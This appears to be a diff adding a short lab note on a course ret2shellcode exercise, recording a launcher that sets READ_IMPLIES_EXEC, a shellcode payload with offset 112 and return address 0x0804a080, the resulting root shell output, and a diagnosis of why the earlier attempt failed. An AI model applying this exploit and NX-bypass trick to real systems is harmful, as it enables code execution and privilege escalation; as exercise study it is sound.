@@ -1,0 +1,12 @@
+[experiment: force READ_IMPLIES_EXEC before exec, then send the course payload]
+launcher: ctypes personality(0x0400000) then os.execv(<absolute path>, ["./ret2shellcode"])
+payload : shellcode.ljust(112, b"A") + p32(0x0804a080)
+
+No system for you this time !!!
+bye bye ~PWNED_RIE
+uid=0(root) gid=0(root) groups=0(root)
+
+[conclusion]
+With READ_IMPLIES_EXEC set, the course buf2 payload gets a shell, which shows
+the buf2 failure is caused by the kernel not setting that flag for this ELF
+(PT_GNU_STACK == RWX), not by the payload or the offset.
